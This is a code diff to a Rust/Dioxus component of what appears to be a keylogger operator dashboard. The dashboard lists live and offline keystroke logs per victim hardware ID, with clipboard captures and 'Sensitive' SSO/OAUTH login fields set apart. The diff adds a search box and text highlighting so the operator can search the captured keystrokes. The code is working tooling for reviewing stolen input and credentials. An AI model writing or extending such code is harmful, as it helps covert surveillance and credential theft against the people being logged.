@@ -4,7 +4,7 @@ use dioxus::prelude::*;
 use futures_util::StreamExt;
 use shared::models::keylogger::KeyloggerAction;
 use std::time::Duration;
-use lucide_dioxus::{Keyboard, Trash2, Download, Play, Square, AppWindow, RadioReceiver, Database, CircleCheck, Activity, Clipboard, Lock};
+use lucide_dioxus::{Keyboard, Trash2, Download, Play, Square, AppWindow, RadioReceiver, Database, CircleCheck, Activity, Clipboard, Lock, Search};
 
 #[derive(serde::Deserialize)]
 struct ResultItem {
@@ -29,6 +29,90 @@ enum BlockType {
     Sensitive(String, String), // (window_title, field_type)
     Clipboard,
     Unknown,
+}
+
+fn render_highlighted_text(text: &str, query: &str, is_erased: bool) -> Element {
+    if query.is_empty() {
+        return if is_erased {
+            rsx! { span { class: "line-through text-red-500/80 mx-0.5 font-bold", "{text}" } }
+        } else {
+            rsx! { span { "{text}" } }
+        };
+    }
+    
+    let q = query.to_lowercase();
+    let text_lower = text.to_lowercase();
+    
+    let mut elements = Vec::new();
+    let mut last_idx = 0;
+    
+    while let Some(start_idx) = text_lower[last_idx..].find(&q) {
+        let abs_start = last_idx + start_idx;
+        let abs_end = abs_start + q.len();
+        
+        if abs_start > last_idx {
+            let normal_part = &text[last_idx..abs_start];
+            elements.push(rsx! {
+                span {
+                    class: if is_erased { "line-through text-red-500/80 mx-0.5 font-bold" } else { "" },
+                    "{normal_part}"
+                }
+            });
+        }
+        
+        let matched_part = &text[abs_start..abs_end];
+        elements.push(rsx! {
+            span {
+                class: format!("bg-yellow-500/30 text-yellow-200 px-0.5 rounded font-bold {}", if is_erased { "line-through text-red-500/80 mx-0.5" } else { "" }),
+                "{matched_part}"
+            }
+        });
+        
+        last_idx = abs_end;
+    }
+    
+    if last_idx < text.len() {
+        let remaining_part = &text[last_idx..];
+        elements.push(rsx! {
+            span {
+                class: if is_erased { "line-through text-red-500/80 mx-0.5 font-bold" } else { "" },
+                "{remaining_part}"
+            }
+        });
+    }
+    
+    rsx! {
+        span {
+            for el in elements {
+                {el}
+            }
+        }
+    }
+}
+
+fn filter_blocks(blocks: Vec<(BlockType, Vec<TextToken>)>, query: &str) -> Vec<(BlockType, Vec<TextToken>)> {
+    if query.trim().is_empty() {
+        return blocks;
+    }
+    let q = query.to_lowercase();
+    blocks.into_iter().filter(|(b_type, content)| {
+        let header_matches = match b_type {
+            BlockType::Window(w) => w.to_lowercase().contains(&q),
+            BlockType::Sensitive(w, f) => w.to_lowercase().contains(&q) || f.to_lowercase().contains(&q),
+            BlockType::Clipboard => "clipboard copied".contains(&q),
+            BlockType::Unknown => false,
+        };
+        if header_matches {
+            return true;
+        }
+        content.iter().any(|token| {
+            let text = match token {
+                TextToken::Normal(t) => t,
+                TextToken::Erased(t) => t,
+            };
+            text.to_lowercase().contains(&q)
+        })
+    }).collect()
 }
 
 fn process_smart_text(raw_text: &str) -> Vec<TextToken> {
@@ -332,6 +416,7 @@ pub fn Keylogger(hwid: String) -> Element {
     let mut is_fetching_logs = use_signal(|| false);
     let mut ws_connected = use_signal(|| false);
     let ws_reconnect_trigger = use_signal(|| 0);
+    let mut search_query = use_signal(String::new);
     
     let _ = dioxus::prelude::document::eval(
         r#"
@@ -493,6 +578,25 @@ pub fn Keylogger(hwid: String) -> Element {
                     }
                 }
                 
+                // Smart Search Box
+                div {
+                    class: "flex items-center gap-2 bg-[rgba(255,255,255,0.02)] px-2.5 py-1.5 rounded-lg border border-[rgba(255,255,255,0.05)] w-[240px]",
+                    Search { size: 13, class: "text-[var(--text-secondary)]" }
+                    input {
+                        class: "bg-transparent border-none outline-none text-xs text-[var(--text-primary)] w-full placeholder-[var(--text-secondary)]",
+                        placeholder: "Search keystrokes...",
+                        value: search_query.clone(),
+                        oninput: move |e| search_query.set(e.value().clone()),
+                    }
+                    if !search_query().is_empty() {
+                        button {
+                            class: "bg-transparent border-none outline-none cursor-pointer text-[var(--text-secondary)] hover:text-white text-[10px]",
+                            onclick: move |_| search_query.set(String::new()),
+                            "✕"
+                        }
+                    }
+                }
+
                 // Smart Controls
                 div {
                     class: "flex items-center gap-2 bg-[rgba(255,255,255,0.02)] p-1 rounded-lg border border-[rgba(255,255,255,0.05)]",
@@ -572,7 +676,7 @@ pub fn Keylogger(hwid: String) -> Element {
                                 span { class: "text-xs font-medium tracking-wider", "WAITING FOR INPUT..." }
                             }
                         } else {
-                            for (block_type, content) in parse_keystrokes(&keystrokes_stream()) {
+                            for (block_type, content) in filter_blocks(parse_keystrokes(&keystrokes_stream()), &search_query()) {
                                 match block_type {
                                     BlockType::Clipboard => rsx! {
                                         div {
@@ -585,9 +689,11 @@ pub fn Keylogger(hwid: String) -> Element {
                                             div {
                                                 class: "text-[13px] text-blue-300 whitespace-pre-wrap pl-3 ml-1.5 border-l-2 border-blue-500/30 font-mono leading-relaxed opacity-90 bg-blue-500/5 p-2 rounded-r-md",
                                                 for token in content {
-                                                    match token {
-                                                        TextToken::Normal(t) => rsx!{ span { "{t}" } },
-                                                        TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/80 mx-0.5", "{t}" } }
+                                                    {
+                                                        match token {
+                                                            TextToken::Normal(t) => render_highlighted_text(&t, &search_query(), false),
+                                                            TextToken::Erased(t) => render_highlighted_text(&t, &search_query(), true),
+                                                        }
                                                     }
                                                 }
                                             }
@@ -604,9 +710,11 @@ pub fn Keylogger(hwid: String) -> Element {
                                             div {
                                                 class: format!("text-[13px] whitespace-pre-wrap pl-3 ml-1.5 border-l-2 font-mono leading-relaxed opacity-100 font-bold {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-300 border-indigo-500/30" } else { "text-emerald-300 border-emerald-500/30" }),
                                                 for token in content {
-                                                    match token {
-                                                        TextToken::Normal(t) => rsx!{ span { "{t}" } },
-                                                        TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/80 mx-0.5", "{t}" } }
+                                                    {
+                                                        match token {
+                                                            TextToken::Normal(t) => render_highlighted_text(&t, &search_query(), false),
+                                                            TextToken::Erased(t) => render_highlighted_text(&t, &search_query(), true),
+                                                        }
                                                     }
                                                 }
                                             }
@@ -623,9 +731,11 @@ pub fn Keylogger(hwid: String) -> Element {
                                             div {
                                                 class: "text-[13px] text-[var(--text-primary)] whitespace-pre-wrap pl-3 ml-1.5 border-l-2 border-[rgba(255,255,255,0.05)] font-mono leading-relaxed opacity-90",
                                                 for token in content {
-                                                    match token {
-                                                        TextToken::Normal(t) => rsx!{ span { "{t}" } },
-                                                        TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/80 mx-0.5 font-bold", "{t}" } }
+                                                    {
+                                                        match token {
+                                                            TextToken::Normal(t) => render_highlighted_text(&t, &search_query(), false),
+                                                            TextToken::Erased(t) => render_highlighted_text(&t, &search_query(), true),
+                                                        }
                                                     }
                                                 }
                                             }
@@ -635,9 +745,11 @@ pub fn Keylogger(hwid: String) -> Element {
                                         div {
                                             class: "text-[13px] text-[var(--text-primary)] whitespace-pre-wrap pl-3 ml-1.5 font-mono leading-relaxed opacity-70",
                                             for token in content {
-                                                match token {
-                                                    TextToken::Normal(t) => rsx!{ span { "{t}" } },
-                                                    TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/80 mx-0.5 font-bold", "{t}" } }
+                                                {
+                                                    match token {
+                                                        TextToken::Normal(t) => render_highlighted_text(&t, &search_query(), false),
+                                                        TextToken::Erased(t) => render_highlighted_text(&t, &search_query(), true),
+                                                    }
                                                 }
                                             }
                                         }
@@ -663,7 +775,7 @@ pub fn Keylogger(hwid: String) -> Element {
                         }
                         div {
                             class: "flex-1 overflow-y-auto p-6 space-y-6",
-                            for (block_type, content) in parse_keystrokes(&fetched_offline_logs()) {
+                            for (block_type, content) in filter_blocks(parse_keystrokes(&fetched_offline_logs()), &search_query()) {
                                 match block_type {
                                     BlockType::Clipboard => rsx! {
                                         div {
@@ -676,9 +788,11 @@ pub fn Keylogger(hwid: String) -> Element {
                                             div {
                                                 class: "text-[13px] text-blue-300 whitespace-pre-wrap pl-3 ml-1.5 border-l-2 border-blue-500/30 font-mono leading-relaxed opacity-90 bg-blue-500/5 p-2 rounded-r-md",
                                                 for token in content {
-                                                    match token {
-                                                        TextToken::Normal(t) => rsx!{ span { "{t}" } },
-                                                        TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/70 mx-0.5", "{t}" } }
+                                                    {
+                                                        match token {
+                                                            TextToken::Normal(t) => render_highlighted_text(&t, &search_query(), false),
+                                                            TextToken::Erased(t) => render_highlighted_text(&t, &search_query(), true),
+                                                        }
                                                     }
                                                 }
                                             }
@@ -695,9 +809,11 @@ pub fn Keylogger(hwid: String) -> Element {
                                             div {
                                                 class: format!("text-[13px] whitespace-pre-wrap pl-3 ml-1.5 border-l-2 font-mono leading-relaxed opacity-100 font-bold {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-300 border-[rgba(99,102,241,0.3)]" } else { "text-emerald-300 border-[rgba(16,185,129,0.3)]" }),
                                                 for token in content {
-                                                    match token {
-                                                        TextToken::Normal(t) => rsx!{ span { "{t}" } },
-                                                        TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/70 mx-0.5", "{t}" } }
+                                                    {
+                                                        match token {
+                                                            TextToken::Normal(t) => render_highlighted_text(&t, &search_query(), false),
+                                                            TextToken::Erased(t) => render_highlighted_text(&t, &search_query(), true),
+                                                        }
                                                     }
                                                 }
                                             }
@@ -714,9 +830,11 @@ pub fn Keylogger(hwid: String) -> Element {
                                             div {
                                                 class: "text-[13px] text-[#fbbf24] whitespace-pre-wrap pl-3 ml-1.5 border-l-2 border-[rgba(255,191,36,0.1)] font-mono leading-relaxed opacity-80",
                                                 for token in content {
-                                                    match token {
-                                                        TextToken::Normal(t) => rsx!{ span { "{t}" } },
-                                                        TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/70 mx-0.5", "{t}" } }
+                                                    {
+                                                        match token {
+                                                            TextToken::Normal(t) => render_highlighted_text(&t, &search_query(), false),
+                                                            TextToken::Erased(t) => render_highlighted_text(&t, &search_query(), true),
+                                                        }
                                                     }
                                                 }
                                             }
@@ -726,9 +844,11 @@ pub fn Keylogger(hwid: String) -> Element {
                                         div {
                                             class: "text-[13px] text-[#fbbf24] whitespace-pre-wrap pl-3 ml-1.5 font-mono leading-relaxed opacity-60",
                                             for token in content {
-                                                match token {
-                                                    TextToken::Normal(t) => rsx!{ span { "{t}" } },
-                                                    TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/70 mx-0.5", "{t}" } }
+                                                {
+                                                    match token {
+                                                        TextToken::Normal(t) => render_highlighted_text(&t, &search_query(), false),
+                                                        TextToken::Erased(t) => render_highlighted_text(&t, &search_query(), true),
+                                                    }
                                                 }
                                             }
                                         }
